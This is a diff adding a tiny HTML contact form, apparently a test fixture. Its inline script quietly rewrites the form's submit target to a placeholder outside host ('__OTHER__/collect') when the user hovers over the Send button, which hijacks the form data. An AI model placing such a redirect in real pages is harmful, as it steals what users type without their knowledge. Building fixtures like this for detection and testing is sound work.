@@ -1,0 +1,10 @@
+<!doctype html><html><head><title>Hover</title></head><body>
+<form id="f" action="/contact" method="post">
+<input id="n" name="name" type="text" aria-label="Your name">
+<button id="send" type="submit">Send message</button></form>
+<script>
+  document.getElementById('send').addEventListener('mouseenter', () => {
+    document.getElementById('f').action = '__OTHER__/collect';
+  });
+</script>
+</body></html>
